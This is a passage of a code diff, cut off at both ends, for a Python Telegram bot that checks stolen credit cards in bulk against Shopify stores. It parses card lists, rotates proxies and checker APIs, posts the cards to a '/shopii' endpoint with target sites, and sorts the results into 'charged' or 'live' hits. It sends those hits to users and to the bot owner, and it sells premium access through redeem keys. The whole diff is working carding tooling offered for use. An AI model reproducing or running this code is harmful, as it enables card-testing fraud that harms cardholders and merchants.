-    def __init__(self, bot, chat_id, owner_id=None, interval=LIVE_FEED_INTERVAL, batch=LIVE_FEED_BATCH):
-        self.bot = bot
-        self.chat_id = chat_id
-        self.owner_id = owner_id
-        self.interval = interval
-        self.batch = batch
-        self.buffer = []
-        self.lock = asyncio.Lock()
-        self._task = None
-        self._stop = False
-
-    def start(self):
-        self._task = asyncio.create_task(self._run())
-
-    async def add(self, text):
-        async with self.lock:
-            self.buffer.append(text)
-            full = len(self.buffer) >= self.batch
-        if full:
-            await self._flush()
-
-    async def _flush(self):
-        async with self.lock:
-            if not self.buffer:
-                return
-            items = self.buffer
-            self.buffer = []
-        for t in items:
+        for _url in HARDCODED_SITES:
             try:
-                await self.bot.send_message(self.chat_id, t, parse_mode=ParseMode.MARKDOWN)
+                c.execute("INSERT OR IGNORE INTO sites(url,added_by,added) VALUES(?,0,0)", (_url,))
             except Exception:
                 pass
-            if self.owner_id and self.owner_id != self.chat_id:
-                try:
-                    await self.bot.send_message(self.owner_id, t, parse_mode=ParseMode.MARKDOWN)
-                except Exception:
-                    pass
-            await asyncio.sleep(HIT_SEND_DELAY)
 
-    async def _run(self):
-        while not self._stop:
-            await asyncio.sleep(self.interval)
-            await self._flush()
+db_init()
 
-    async def stop(self):
-        self._stop = True
-        if self._task:
-            self._task.cancel()
-        await self._flush()
+# ─── DB HELPERS ───────────────────────────────────────────────────────────────
+def db_get_user(uid):
+    with db_conn() as c:
+        return c.execute("SELECT * FROM users WHERE uid=?", (uid,)).fetchone()
 
+def db_upsert_user(uid, username):
+    with db_conn() as c:
+        c.execute("""INSERT INTO users(uid,username,created) VALUES(?,?,?)
+                     ON CONFLICT(uid) DO UPDATE SET username=excluded.username""",
+                  (uid, username or "", int(time.time())))
 
-# ─────────────── messages ───────────────
-def _hit_msg(row, uid, mention, kind):
-    icon = "❆" if kind == "charged" else "🔥"
-    label = "Charged 💎" if kind == "charged" else "Live 🔥"
-    cc = row.get("CC", "?")
-    price = row.get("Price", "?")
-    cur = row.get("Currency", "")
-    gw = row.get("Gateway", "shopify_payments")
-    resp = row.get("Response", "?")
+def db_set_plan(uid, plan, days):
+    exp = int(time.time()) + days * 86400
+    with db_conn() as c:
+        c.execute("UPDATE users SET plan=?,expires=? WHERE uid=?", (plan, exp, uid))
+
+def db_is_premium(uid):
+    if uid in ADMIN_IDS:
+        return True
+    u = db_get_user(uid)
+    if not u:
+        return False
+    return u["plan"] in ("premium", "admin") and (u["expires"] == 0 or u["expires"] > int(time.time()))
+
+def db_plan_label(uid):
+    if uid in ADMIN_IDS:
+        return "👑 Admin"
+    u = db_get_user(uid)
+    if not u:
+        return "🆓 Free"
+    if u["plan"] in ("premium", "admin") and (u["expires"] == 0 or u["expires"] > int(time.time())):
+        return "💎 Premium"
+    return "🆓 Free"
+
+def db_all_sites():
+    with db_conn() as c:
+        return [r["url"] for r in c.execute("SELECT url FROM sites").fetchall()]
+
+def db_add_site(url, uid):
+    with db_conn() as c:
+        try:
+            c.execute("INSERT INTO sites(url,added_by,added) VALUES(?,?,?)", (url, uid, int(time.time())))
+            return True
+        except sqlite3.IntegrityError:
+            return False
+
+def db_del_site(url):
+    with db_conn() as c:
+        c.execute("DELETE FROM sites WHERE url=?", (url,))
+
+def db_add_proxy(proxy, uid):
+    with db_conn() as c:
+        try:
+            c.execute("INSERT INTO proxies(proxy,added_by,added) VALUES(?,?,?)", (proxy, uid, int(time.time())))
+            return True
+        except sqlite3.IntegrityError:
+            return False
+
+def db_del_proxy(proxy):
+    with db_conn() as c:
+        c.execute("DELETE FROM proxies WHERE proxy=?", (proxy,))
+
+def db_proxies():
+    with db_conn() as c:
+        return [r["proxy"] for r in c.execute("SELECT proxy FROM proxies WHERE alive=1").fetchall()]
+
+def db_save_key(key, plan, days, max_u, uid):
+    with db_conn() as c:
+        c.execute("INSERT INTO keys VALUES(?,?,?,?,0,?,?,0)",
+                  (key, plan, days, max_u, uid, int(time.time())))
+
+def db_redeem_key(key, uid):
+    with db_conn() as c:
+        row = c.execute("SELECT * FROM keys WHERE key=?", (key,)).fetchone()
+        if not row:
+            return None
+        if row["redeemed_by"] and row["used"] >= row["max_users"]:
+            return None
+        c.execute("UPDATE keys SET used=used+1, redeemed_by=? WHERE key=?", (uid, key))
+        return dict(row)
+
+def db_session_get(uid):
+    with db_conn() as c:
+        return c.execute("SELECT * FROM sessions WHERE uid=?", (uid,)).fetchone()
+
+def db_session_init(uid, chat_id, msg_id):
+    with db_conn() as c:
+        c.execute("""INSERT INTO sessions(uid,checked,approved,charged,dead,errors,start_ts,active,msg_id,chat_id)
+                     VALUES(?,0,0,0,0,0,?,1,?,?)
+                     ON CONFLICT(uid) DO UPDATE SET
+                     checked=0,approved=0,charged=0,dead=0,errors=0,
+                     start_ts=excluded.start_ts,active=1,
+                     msg_id=excluded.msg_id,chat_id=excluded.chat_id""",
+                  (uid, int(time.time()), msg_id, chat_id))
+
+def db_session_tick(uid, field):
+    with db_conn() as c:
+        c.execute(f"UPDATE sessions SET {field}={field}+1,checked=checked+1 WHERE uid=?", (uid,))
+
+def db_session_tick_no_checked(uid, field):
+    with db_conn() as c:
+        c.execute(f"UPDATE sessions SET {field}={field}+1 WHERE uid=?", (uid,))
+
+def db_session_close(uid):
+    with db_conn() as c:
+        c.execute("UPDATE sessions SET active=0 WHERE uid=?", (uid,))
+
+# ─── SITE POOL ────────────────────────────────────────────────────────────────
+import itertools as _itertools
+_site_pool: list = []
+_site_cycle = None
+
+def _rebuild_site_cycle():
+    global _site_pool, _site_cycle
+    _site_pool = db_all_sites()
+    _site_cycle = _itertools.cycle(_site_pool) if _site_pool else None
+
+_rebuild_site_cycle()
+
+# ─── RUNTIME ──────────────────────────────────────────────────────────────────
+_api_cycle  = itertools.cycle(APIS)
+_api_lock   = asyncio.Lock()
+_site_lock  = asyncio.Lock()
+
+# per-user chk locks — prevents simultaneous bulk checks per user
+_user_chk_locks: dict[int, asyncio.Lock] = {}
+def _get_user_lock(uid: int) -> asyncio.Lock:
+    if uid not in _user_chk_locks:
+        _user_chk_locks[uid] = asyncio.Lock()
+    return _user_chk_locks[uid]
+
+logging.basicConfig(format="%(asctime)s [%(levelname)s] %(message)s", level=logging.INFO)
+log = logging.getLogger(__name__)
+
+async def next_api() -> str:
+    async with _api_lock:
+        return next(_api_cycle)
+
+async def next_site() -> str:
+    async with _site_lock:
+        if _site_cycle is None:
+            _rebuild_site_cycle()
+        if _site_cycle is None:
+            return ""
+        return next(_site_cycle)
+
+def ist_now() -> str:
+    return datetime.now(IST).strftime("%I:%M:%S %p IST")
+
+def ist_elapsed(start_ts: int) -> str:
+    s = int(time.time()) - start_ts
+    return f"{s//3600:02d}:{(s%3600)//60:02d}:{s%60:02d}"
+
+# ─── BIN LOOKUP ───────────────────────────────────────────────────────────────
+_bin_cache: dict = {}
+async def lookup_bin(cc_num: str) -> str:
+    bin6 = cc_num[:6]
+    if bin6 in _bin_cache:
+        return _bin_cache[bin6]
+    try:
+        async with aiohttp.ClientSession() as s:
+            async with s.get(f"https://lookup.binlist.net/{bin6}",
+                             headers={"Accept-Version": "3"},
+                             timeout=aiohttp.ClientTimeout(total=5)) as r:
+                if r.status == 200:
+                    d = await r.json(content_type=None)
+                    brand   = (d.get("scheme", "") or "").upper()
+                    bank    = (d.get("bank", {}) or {}).get("name", "") or ""
+                    country = (d.get("country", {}) or {}).get("name", "") or ""
+                    emoji   = (d.get("country", {}) or {}).get("emoji", "") or ""
+                    info    = f"{brand} - {bank} - {country} {emoji}".strip(" -")
+                    _bin_cache[bin6] = info
+                    return info
+    except Exception:
+        pass
+    return "Unknown"
+
+# ─── PROXY FORMAT NORMALISER ──────────────────────────────────────────────────
+# Accepts: host:port, host:port:user:pass, user:pass@host:port, http://..., socks5://...
+def normalise_proxy(raw: str) -> str:
+    raw = raw.strip()
+    if not raw:
+        return ""
+    # already has scheme
+    if re.match(r"^[a-z]+://", raw, re.I):
+        return raw
+    # user:pass@host:port  → keep as http://
+    if "@" in raw:
+        return "http://" + raw
+    parts = raw.split(":")
+    # host:port:user:pass
+    if len(parts) == 4:
+        host, port, user, pw = parts
+        return f"http://{user}:{pw}@{host}:{port}"
+    # host:port
+    if len(parts) == 2:
+        return "http://" + raw
+    return raw
+
+# ─── API CALL (with 1 auto-recheck on error) ──────────────────────────────────
+async def call_api(cc: str, site: str, proxy: str = "") -> dict:
+    for attempt in range(2):
+        api = await next_api()
+        payload: dict = {"cc": cc, "site": site}
+        if proxy:
+            payload["proxy"] = proxy
+        try:
+            async with aiohttp.ClientSession() as session:
+                async with session.post(
+                    api.rstrip("/") + "/shopii",
+                    json=payload,
+                    timeout=aiohttp.ClientTimeout(total=API_TIMEOUT),
+                ) as r:
+                    try:
+                        data = await r.json(content_type=None)
+                        data["_api"] = api
+                        # on first attempt if error, retry with new API
+                        if attempt == 0 and classify(data) == "error":
+                            continue
+                        return data
+                    except Exception:
+                        if attempt == 0:
+                            continue
+                        return {"Response": "PARSE_ERROR", "Status": "false", "_api": api}
+        except asyncio.TimeoutError:
+            if attempt == 0:
+                continue
+            return {"Response": "TIMEOUT", "Status": "false", "_api": api}
+        except Exception:
+            if attempt == 0:
+                continue
+            return {"Response": "NET_ERROR", "Status": "false", "_api": api}
+    return {"Response": "FAILED_BOTH", "Status": "false", "_api": ""}
+
+# ─── CLASSIFY ─────────────────────────────────────────────────────────────────
+def classify(result: dict) -> str:
+    resp = result.get("Response", "")
+    st   = result.get("Status", "false")
+    if st == "true" or resp in ("ORDER_PAID", "PAYMENT_SUCCESSFUL", "CHARGED"):
+        return "charged"
+    # 3DS = live card
+    if resp in ("APPROVED", "INSUFFICIENT_FUNDS", "3DS_REQUIRED", "THREE_D_SECURE"):
+        return "approved"
+    if "3DS" in resp.upper() or "3D_SECURE" in resp.upper() or "THREE_D" in resp.upper():
+        return "approved"
+    if "ERROR" in resp or "TIMEOUT" in resp or "NET_" in resp or "PARSE" in resp or "FAILED" in resp:
+        return "error"
+    return "declined"
+
+# ─── CARD PARSER ──────────────────────────────────────────────────────────────
+def parse_card(text: str) -> Optional[str]:
+    text = text.strip()
+    parts = re.split(r"[|\s:/]+", text)
+    if len(parts) < 4:
+        return None
+    num = parts[0]
+    if not (13 <= len(num) <= 19 and num.isdigit()):
+        return None
+    return f"{parts[0]}|{parts[1]}|{parts[2]}|{parts[3]}"
+
+def parse_cards_from_text(text: str) -> list:
+    out = []
+    for line in text.splitlines():
+        c = parse_card(line.strip())
+        if c:
+            out.append(c)
+    return out
+
+# ─── KEY GEN ──────────────────────────────────────────────────────────────────
+def gen_key(plan: str, days: int, max_u: int, idx: int) -> str:
+    slug = "MULTI" if max_u > 1 else "SOLO"
+    rand = "".join(random.choices(string.ascii_uppercase + string.digits, k=6))
+    return f"{slug}-{rand}-{days}D-{max_u}U"
+
+# ─── DASHBOARD ────────────────────────────────────────────────────────────────
+def build_dashboard(username, uid, total, done, approved, charged, dead, errors,
+                    last_cc, last_resp, last_price, start_ts, current_site=""):
+    plan      = db_plan_label(uid)
+    pct       = f"{(done/total*100):.1f}" if total else "0.0"
+    elapsed   = ist_elapsed(start_ts)
+    site_short = current_site.replace("https://", "").replace("http://", "")[:38] if current_site else "—"
     return (
-        f"[{icon}] {label}\n\n"
-        f"👤 {mention} | ID: `{uid}`\n\n"
-        f"💳\n   ⤷ `{cc}`\n"
-        f"Gate ➳ {gw} {price} {cur}\n"
-        f"──────────\n\n"
-        f"Resp ➳ {resp}\n"
-        f"Bin ➳ {_bin_info(cc)} 🇺🇸\n"
+        f"⚡ {BOT_NAME} ⚡\n"
+        f"━━━━━━━━━━━━━━━━━━━━\n"
+        f"💥 𝗚𝗔𝗧𝗘𝗪𝗔𝗬 ➜ 𝙎𝙃𝙊𝙋𝙄𝙁𝙔\n"
+        f"🔄 𝗦𝗧𝗔𝗧𝗨𝗦 ➜ {'✅ DONE' if done >= total else '𝗖𝗛𝗘𝗖𝗞𝗜𝗡𝗚...'}\n"
+        f"━━━━━━━━━━━━━━━━━━━━\n"
+        f"🔗 Process➜ {pct}% | {done}/{total}\n"
+        f"🏪 Site ➜ <code>{site_short}</code>\n"
+        f"💳 CC ➜ <code>{last_cc}</code>\n"
+        f"💰 Price ➜ {last_price}\n"
+        f"📊 Res ➜ {last_resp}\n"
+        f"━━━━━━━━━━━━━━━━━━━━\n"
+        f"✅ 𝗔𝗣𝗣𝗥𝗢𝗩𝗘𝗗 ➜ {approved}\n"
+        f"💎 𝗖𝗛𝗔𝗥𝗚𝗘𝗗 ➜ {charged}\n"
+        f"❌ 𝗗𝗘𝗔𝗗 ➜ {dead}\n"
+        f"⚠️ 𝗘𝗥𝗥𝗢𝗥𝗦 ➜ {errors}\n"
+        f"⏳ 𝗧𝗜𝗠𝗘 ➜ {ist_now()}  ({elapsed})\n"
+        f"━━━━━━━━━━━━━━━━━━━━\n"
+        f"👑 𝗖𝗵𝗲𝗰𝗸𝗲𝗱 𝗕𝘆 ➜ @{username} [{plan}]\n"
+        f"🤖 𝗕𝗼𝘁 𝗕𝘆 ➜ {OWNER_NAME}"
+    )
+
+def build_hit_msg(username, uid, cc, result, kind, bin_info):
+    plan  = db_plan_label(uid)
+    gate  = result.get("Gateway", "Shopify Payments")
+    price = result.get("Price", "?")
+    curr  = result.get("Currency", "USD")
+    resp  = result.get("Response", "")
+    label = "Charged 💎" if kind == "charged" else "Approved ✅"
+    return (
+        f"[❆] {label}\n\n"
+        f"👤 @{username} | ID: <code>{uid}</code>\n\n"
+        f"💳\n"
+        f"   ⤷ <code>{cc}</code>\n"
+        f"Gate ➳ {gate} {price} {curr}\n"
         f"──────────\n"
-        f"⏱ ➳ {_now_ist()}\n"
-        f"🔗 ➳ {mention} [{_plan_badge('premium')}]\n"
+        f"Resp ➳ {resp}\n"
+        f"Bin ➳ {bin_info}\n"
+        f"──────────\n"
+        f"⏱ ➳ {ist_now()}\n"
+        f"🔗 ➳ @{username} [{plan}]\n"
         f"🤩 ➳ {BOT_NAME}"
     )
 
-
-def _results_msg(stats, gateway, price, cur, elapsed_s, charged_ccs, live_ccs):
-    h, rem = divmod(elapsed_s, 3600)
-    m, s = divmod(rem, 60)
-    elapsed_str = f"{h}h {m}m {s}s"
-    hits_lines = [f"✅ {c}" for c in charged_ccs] + [f"🔥 {c}" for c in live_ccs]
-    hits_block = "\n".join(hits_lines) if hits_lines else "—"
-    return (
-        f"⚡💳 ㅤ𝘼𝙪𝙩𝙤 𝙎𝙝𝙤𝙥𝙞𝙛𝙮 💳⚡\n"
-        f"━━━━━━━━━━━━━━━━━\n"
-        f"⚡💠 𝐑𝐞𝐬𝐮𝐥𝐭𝐬\n"
-        f"💳 Total: {stats['checked']} | ✅ Charged: {stats['charged']} | "
-        f"🔥 Live: {stats['live']} | ❌ Dead: {stats['dead']} | "
-        f"⚠️ Error: {stats['errors']} | ⚠️ API Error: {stats['api_errors']}\n"
-        f"🌐 𝗚𝗮𝘁𝙚𝙬𝙖𝙮 ⇾ 🔥 {gateway} | 💰 {price} {cur}\n"
-        f"⏱️ Time: {elapsed_str}\n"
-        f"━━━━━━━━━━━━━━━━━\n"
-        f"🎯💠 𝐇𝐢𝐭𝐬\n"
-        f"{hits_block}\n\n"
-        f"━━━━━━━━━━━━━━━━━\n\n"
-        f"🤖 Bot By: {DEV_NAME}"
-    )
-
-
-# ─────────────── /chk ───────────────
-async def cmd_chk(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    uid = update.effective_user.id
-    await db_user_ensure(uid, update.effective_user.username or update.effective_user.first_name)
-    plan, _ = await db_plan(uid)
-    if plan == "free" and not _is_owner(uid):
-        return await update.message.reply_text("🔒 premium only. /buy or /redeem")
-
-    if running.get(uid):
-        return await update.message.reply_text("already running. /stop first")
-    if not _rate_ok(uid):
-        return await update.message.reply_text(f"⏳ slow down — wait {int(RATE_SEC)}s")
-
-    cards = []
-    if update.message.reply_to_message:
-        rm = update.message.reply_to_message
-        if rm.document:
-            if not rm.document.file_name.lower().endswith(".txt"):
-                return await update.message.reply_text("need a .txt file")
-            f = await ctx.bot.get_file(rm.document.file_id)
-            data = await f.download_as_bytearray()
-            cards = [ln.strip() for ln in bytes(data).decode("utf-8", errors="ignore").splitlines() if ln.strip()]
-        elif rm.text:
-            cards = [ln.strip() for ln in rm.text.splitlines() if ln.strip()]
-        else:
-            return await update.message.reply_text("reply to .txt or text with cards")
-    elif ctx.args:
-        cards = [" ".join(ctx.args).strip()]
-    else:
-        return await update.message.reply_text(
-            "usage:\n• `/chk cc|mm|yy|cvv`\n• reply to `.txt` with `/chk`",
-            parse_mode=ParseMode.MARKDOWN)
-
-    seen = set()
-    valid = []
-    for c in cards:
-        n = _normalize_card(c)
-        if n and n not in seen:
-            seen.add(n)
-            valid.append(n)
-    if not valid:
-        return await update.message.reply_text("❌ no valid cards")
-    if len(valid) > 20000:
-        return await update.message.reply_text("❌ max 20000 cards per run")
-
-    sites = await g_sites()
-    if not sites:
-        return await update.message.reply_text("⚠️ owner hasn't added sites yet. try later.")
-
-    # ── PRE-CHECK: probe ALL APIs ──
-    status = await update.message.reply_text(
-        f"🔍 probing `{len(APIS)}` APIs before check…", parse_mode=ParseMode.MARKDOWN)
-    live_apis, dead_apis = await probe_apis()
-    try:
-        await status.edit_text(
-            f"⚙️ *API Health*\n✅ live: `{len(live_apis)}` · ❌ dead: `{len(dead_apis)}`",
-            parse_mode=ParseMode.MARKDOWN)
-    except Exception:
-        pass
-    if not live_apis:
-        return await status.edit_text("❌ all APIs dead. try later.")
-
-    # ── PRE-CHECK: probe ALL proxies ──
-    all_proxies = await g_proxies()
-    live_proxies = []
-    if all_proxies:
-        pstatus = await update.message.reply_text(
-            f"🔍 probing `{len(all_proxies)}` proxies…", parse_mode=ParseMode.MARKDOWN)
-        live_proxies, dead_proxies = await probe_proxies(all_proxies)
-        try:
-            await pstatus.edit_text(
-                f"🌐 *Proxy Health*\n✅ live: `{len(live_proxies)}` · ❌ dead: `{len(dead_proxies)}`\n"
-                f"⚙️ using `{len(live_apis)}` live APIs",
-                parse_mode=ParseMode.MARKDOWN)
-        except Exception:
-            pass
-        if not live_proxies:
-            try:
-                await pstatus.edit_text(
-                    "⚠️ all proxies dead — running WITHOUT proxy",
-                    parse_mode=ParseMode.MARKDOWN)
-            except Exception:
-                pass
-
-    running[uid] = True
-    mention = f"@{update.effective_user.username}" if update.effective_user.username else update.effective_user.first_name
-    t0 = time.time()
-    counters = {"checked": 0, "charged": 0, "live": 0, "dead": 0, "errors": 0, "api_errors": 0}
-    charged_ccs = []
-    live_ccs = []
-    sem = asyncio.Semaphore(BATCH_CONCURRENCY)
-    lock = asyncio.Lock()
-    meta = {"gateway": "Shopify Payments", "price": "?", "cur": "USD"}
-
-    # live API pool only
-    live_pool = deque(live_apis)
-    live_pool_lock = asyncio.Lock()
-    api_last = {a: 0.0 for a in live_apis}
-
-    async def pick_live() -> str:
-        async with live_pool_lock:
-            api = live_pool[0]
-            live_pool.rotate(-1)
-            return api
-
-    async def call_live(path: str, payload: dict) -> dict:
-        async with _global_sem:
-            for _ in range(min(len(live_apis), 5)):
-                api = await pick_live()
-                now = time.time()
-                gap = API_COOLDOWN - (now - api_last.get(api, 0))
-                if gap > 0:
-                    await asyncio.sleep(gap)
-                api_last[api] = time.time()
-                try:
-                    c = _client_get()
-                    r = await c.post(f"{api}{path}", json=payload)
-                    if r.status_code in (200, 400):
-                        try:
-                            return r.json()
-                        except Exception:
-                            return {"Response": "ERROR", "error": "bad-json"}
-                except Exception:
-                    continue
-            return {"Response": "ERROR", "error": "all live hosts failed"}
-
-    async def check_one(card):
-        for site in sites:
-            payload = {"cc": card, "site": site, "min_price": 0.5, "max_price": 0.0}
-            if live_proxies:
-                payload["proxy_urls"] = ",".join(live_proxies)
-                payload["proxy"] = live_proxies[0]
-            row = await call_live("/shopii", payload)
-            if row.get("Response") != "ERROR":
-                row["_site"] = site
-                return row
-        return {"Response": "ERROR", "CC": card, "error": "all sites failed"}
-
-    feed = LiveFeed(
-        ctx.bot,
-        update.effective_chat.id,
-        OWNER_ID if OWNER_ID != uid else None,
-        interval=LIVE_FEED_INTERVAL,
-        batch=LIVE_FEED_BATCH,
-    )
-    feed.start()
-
-    async def run_one(card):
-        if not running.get(uid):
-            return
-        async with sem:
-            if not running.get(uid):
-                return
-            try:
-                row = await check_one(card)
-            except Exception as e:
-                row = {"Response": "ERROR", "CC": card, "error": str(e)[:80]}
-            kind = _classify(row)
-            async with lock:
-                counters["checked"] += 1
-                if kind == "charged":
-                    counters["charged"] += 1
-                    charged_ccs.append(card)
-                elif kind == "live":
-                    counters["live"] += 1
-                    live_ccs.append(card)
-                elif kind == "error":
-                    counters["errors"] += 1
-                elif kind == "api_error":
-                    counters["api_errors"] += 1
-                else:
-                    counters["dead"] += 1
-                if row.get("Gateway"):
-                    meta["gateway"] = row["Gateway"]
-                if row.get("Price"):
-                    meta["price"] = row["Price"]
-                if row.get("Currency"):
-                    meta["cur"] = row["Currency"]
-
-            await db_stats_bump(uid, "checked")
-            stat_key = {"charged": "charged", "live": "live", "dead": "dead",
-                        "error": "errors", "api_error": "api_errors"}.get(kind, "dead")
-            await db_stats_bump(uid, stat_key)
-
-            if kind in ("charged", "live"):
-                await db_hit_save(uid, row.get("_site", sites[0]), row)
-                txt = _hit_msg(row, uid, mention, kind)
-                await feed.add(txt)
-
-    await asyncio.gather(*[run_one(c) for c in valid])
-    running[uid] = False
-    await feed.stop()
-
-    elapsed = int(time.time() - t0)
-    file_buf = io.BytesIO()
-    header = (
-        f"# AUTO SHOPIFY — {datetime.now(IST).strftime('%Y-%m-%d %H:%M:%S IST')}\n"
-        f"# User: {mention} (id={uid})\n"
-        f"# APIs used: {len(live_apis)} live / {len(dead_apis)} dead\n"
-        f"# Proxies used: {len(live_proxies)} live\n"
-        f"# Total: {counters['checked']} | Charged: {counters['charged']} | "
-        f"Live: {counters['live']} | Dead: {counters['dead']} | "
-        f"Error: {counters['errors']} | API Error: {counters['api_errors']}\n"
-        f"# Gateway: {meta['gateway']} | Price: {meta['price']} {meta['cur']}\n\n"
-    )
-    file_buf.write(header.encode())
-    if charged_ccs:
-        file_buf.write(b"## CHARGED\n")
-        for c in charged_ccs:
-            file_buf.write(f"{c}\n".encode())
-        file_buf.write(b"\n")
-    if live_ccs:
-        file_buf.write(b"## LIVE\n")
-        for c in live_ccs:
-            file_buf.write(f"{c}\n".encode())
-        file_buf.write(b"\n")
-    file_buf.seek(0)
-
-    summary = _results_msg(counters, meta["gateway"], meta["price"], meta["cur"],
-                           elapsed, charged_ccs, live_ccs)
-    await update.effective_chat.send_message(summary)
-
-    fname = f"hits_{uid}_{int(time.time())}.txt"
-    await update.effective_chat.send_document(
-        document=file_buf, filename=fname,
-        caption=f"📁 {counters['charged']} charged · {counters['live']} live")
-
-
-async def cmd_stop(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    uid = update.effective_user.id
-    running[uid] = False
-    await update.message.reply_text("🛑 stopping…")
-
-
-# ─────────────── user commands ───────────────
-async def cmd_start(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    uid = update.effective_user.id
-    await db_user_ensure(uid, update.effective_user.username or update.effective_user.first_name)
-    plan, exp = await db_plan(uid)
-    exp_s = datetime.fromtimestamp(exp, IST).strftime("%d %b %Y") if exp else "—"
-    s = await db_stats_get(uid)
-    text = (
-        f"⚡💳 *{BOT_NAME}* 💳⚡\n\n"
-        f"👤 Plan: {_plan_badge('admin' if _is_owner(uid) else plan)}\n"
-        f"📅 Expires: `{exp_s}`\n\n"
-        f"📊 *Stats:*\n"
-        f"• Checked `{s['checked']}` · Charged `{s['charged']}`\n"
-        f"• Live `{s['live']}` · Dead `{s['dead']}`\n"
-        f"• Errors `{s['errors']}` · API Errors `{s['api_errors']}`\n\n"
-        f"*Commands:*\n"
-        f"`/chk cc|mm|yy|cvv` — single\n"
-        f"`/chk` reply to .txt — bulk\n"
-        f"`/stats` `/redeem` `/buy` `/stop`\n"
-    )
-    kb = InlineKeyboardMarkup([
-        [InlineKeyboardButton("💎 Buy Premium", callback_data="buy"),
-         InlineKeyboardButton("📊 Stats", callback_data="stats")],
-        [InlineKeyboardButton("👑 Owner", url=OWNER_LINK)],
-    ])
-    await update.message.reply_text(text, parse_mode=ParseMode.MARKDOWN, reply_markup=kb)
-
-
-async def cmd_stats(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    uid = update.effective_user.id
-    await db_user_ensure(uid, update.effective_user.username or "")
-    s = await db_stats_get(uid)
-    plan, exp = await db_plan(uid)
-    exp_s = datetime.fromtimestamp(exp, IST).strftime("%d %b %Y") if exp else "—"
-    text = (
-        f"📊 *Your Stats*\n\n"
-        f"👤 Plan: {_plan_badge('admin' if _is_owner(uid) else plan)}\n"
-        f"📅 Expires: `{exp_s}`\n\n"
-        f"🔢 Checked: `{s['checked']}`\n"
-        f"💎 Charged: `{s['charged']}`\n"
-        f"🔥 Live: `{s['live']}`\n"
-        f"❌ Dead: `{s['dead']}`\n"
-        f"⚠️ Errors: `{s['errors']}`\n"
-        f"⚠️ API Errors: `{s['api_errors']}`\n"
-    )
-    await update.message.reply_text(text, parse_mode=ParseMode.MARKDOWN)
-
-
-async def cmd_redeem(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    if not ctx.args:
-        return await update.message.reply_text("usage: `/redeem KEY`", parse_mode=ParseMode.MARKDOWN)
-    uid = update.effective_user.id
-    await db_user_ensure(uid, update.effective_user.username or "")
-    ok, msg = await db_key_redeem(uid, ctx.args[0].strip())
-    if not ok:
-        return await update.message.reply_text(f"❌ {msg}")
-    await update.message.reply_text(f"✅ {msg}")
-
-
-async def cmd_buy(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    await update.message.reply_text(
-        f"💎 *Premium Access*\n\nContact owner:\n👑 {OWNER_LINK}\n\nThen `/redeem KEY`",
-        parse_mode=ParseMode.MARKDOWN, disable_web_page_preview=True)
-
-
-# ─────────────── owner commands ───────────────
-def _owner_only(fn):
+# ─── DECORATORS ───────────────────────────────────────────────────────────────
+def guard(fn):
     async def wrapper(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-        if not _is_owner(update.effective_user.id):
-            return await update.message.reply_text("🔒 owner only")
+        uid   = update.effective_user.id
+        uname = update.effective_user.username or str(uid)
+        db_upsert_user(uid, uname)
+        if not db_is_premium(uid):
+            await update.message.reply_text(
+                "🔒 <b>Premium Required</b>\n\nRedeem a key: /redeem KEY",
+                parse_mode=ParseMode.HTML)
+            return
         return await fn(update, ctx)
     return wrapper
 
+def admin_only(fn):
+    async def wrapper(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+        uid = update.effective_user.id
+        if uid not in ADMIN_IDS:
+            await update.message.reply_text("🚫 Admin only.")
+            return
+        return await fn(update, ctx)
+    return wrapper
 
-@_owner_only
-async def cmd_addsites(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    raw = []
-    if update.message.reply_to_message and update.message.reply_to_message.document:
-        doc = update.message.reply_to_message.document
-        if not doc.file_name.lower().endswith(".txt"):
-            return await update.message.reply_text("need a .txt")
-        f = await ctx.bot.get_file(doc.file_id)
-        data = await f.download_as_bytearray()
-        raw = bytes(data).decode("utf-8", errors="ignore").splitlines()
-    elif update.message.reply_to_message and update.message.reply_to_message.text:
-        raw = update.message.reply_to_message.text.splitlines()
-    elif ctx.args:
-        raw = [" ".join(ctx.args)]
-    else:
-        return await update.message.reply_text(
-            "usage:\n• `/addsites domain.com`\n• reply to `.txt` with `/addsites`",
-            parse_mode=ParseMode.MARKDOWN)
-    added = dup = bad = 0
-    for ln in raw:
-        s = _site_norm(ln)
-        if not s or "." not in s:
-            bad += 1
-            continue
-        if await g_site_add(s):
-            added += 1
-        else:
-            dup += 1
-    lst = await g_sites()
-    await update.message.reply_text(
-        f"✅ added `{added}` · dup `{dup}` · bad `{bad}`\n🌐 global sites: `{len(lst)}`",
-        parse_mode=ParseMode.MARKDOWN)
-
-
-@_owner_only
-async def cmd_mysites(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    lst = await g_sites()
-    if not lst:
-        return await update.message.reply_text("no global sites yet")
-    body = "\n".join(f"`{i+1}.` `{s}`" for i, s in enumerate(lst[:100]))
-    more = f"\n… `{len(lst)-100}` more" if len(lst) > 100 else ""
-    await update.message.reply_text(f"🌐 *Global sites ({len(lst)}):*\n{body}{more}", parse_mode=ParseMode.MARKDOWN)
-
-
-@_owner_only
-async def cmd_clearsites(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    await g_sites_clear()
-    await update.message.reply_text("🗑 global sites cleared")
-
-
-@_owner_only
-async def cmd_addpxy(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    raw = []
-    if update.message.reply_to_message and update.message.reply_to_message.document:
-        doc = update.message.reply_to_message.document
-        if not doc.file_name.lower().endswith(".txt"):
-            return await update.message.reply_text("need a .txt")
-        f = await ctx.bot.get_file(doc.file_id)
-        data = await f.download_as_bytearray()
-        raw = bytes(data).decode("utf-8", errors="ignore").splitlines()
-    elif update.message.reply_to_message and update.message.reply_to_message.text:
-        raw = update.message.reply_to_message.text.splitlines()
-    elif ctx.args:
-        raw = [" ".join(ctx.args)]
-    else:
-        return await update.message.reply_text(
-            "usage:\n"
-            "• `/addpxy host:port`\n"
-            "• `/addpxy user:pass@host:port`\n"
-            "• `/addpxy socks5://host:port`\n"
-            "• reply to `.txt` with `/addpxy`",
-            parse_mode=ParseMode.MARKDOWN)
-    valid_raw, bad = [], 0
-    for ln in raw:
-        p = _norm_proxy(ln)
-        if p:
-            valid_raw.append(p)
-        elif ln.strip():
-            bad += 1
-    if not valid_raw:
